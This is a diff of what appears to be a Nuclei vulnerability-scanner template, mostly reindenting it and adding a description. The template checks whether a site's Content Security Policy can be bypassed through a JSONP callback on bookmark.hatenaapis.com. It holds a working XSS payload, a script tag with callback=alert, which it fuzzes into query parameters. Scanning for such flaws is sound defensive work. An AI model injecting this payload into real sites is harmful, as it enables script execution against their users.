@@ -5,51 +5,52 @@ info:
   author: renniepak,DhiyaneshDK
   severity: medium
   reference:
-    - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
+  - https://github.com/renniepak/CSPBypass/blob/main/data.tsv
   metadata:
     verified: true
   tags: xss,csp-bypass,hatenaapis-bookmark,vuln
 
+  description: The website's Content Security Policy (CSP), a security control, can be bypassed. This could allow malicious scripts (XSS) to run, risking user data and website integrity. The IT or web development team should review and strengthen the CSP configuration.
 flow: http(1) && headless(1)
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: header
-        words:
-          - "Content-Security-Policy"
-          - "hatenaapis.com"
-        condition: and
-        internal: true
+  matchers:
+  - type: word
+    part: header
+    words:
+    - "Content-Security-Policy"
+    - "hatenaapis.com"
+    condition: and
+    internal: true
 
 headless:
-  - steps:
-      - action: navigate
-        args:
-          url: "{{BaseURL}}"
+- steps:
+  - action: navigate
+    args:
+      url: "{{BaseURL}}"
 
-      - action: waitdialog
-        name: hatenaapis_bookmark_csp_xss
-        args:
-          max-duration: 5s
+  - action: waitdialog
+    name: hatenaapis_bookmark_csp_xss
+    args:
+      max-duration: 5s
 
-    payloads:
-      injection:
-        - '<script src="https://bookmark.hatenaapis.com/count/entry?url=x&callback=alert"></script>'
+  payloads:
+    injection:
+    - '<script src="https://bookmark.hatenaapis.com/count/entry?url=x&callback=alert"></script>'
 
-    fuzzing:
-      - part: query
-        type: replace
-        mode: single
-        fuzz:
-          - "{{url_encode(injection)}}"
+  fuzzing:
+  - part: query
+    type: replace
+    mode: single
+    fuzz:
+    - "{{url_encode(injection)}}"
 
-    matchers:
-      - type: dsl
-        dsl:
-          - "hatenaapis_bookmark_csp_xss == true"
+  matchers:
+  - type: dsl
+    dsl:
+    - "hatenaapis_bookmark_csp_xss == true"
 # digest: 4b0a00483046022100a14ec884e06e0ce77b343bf305fb939a689bd26d2f5b048bd65351f89f2f05bb0221008e4810533407487c7d6b4dec3fd729e6916140e5df87184e430c2a3cf0f55f7d:922c64590222798bb761d5b6d8e72950
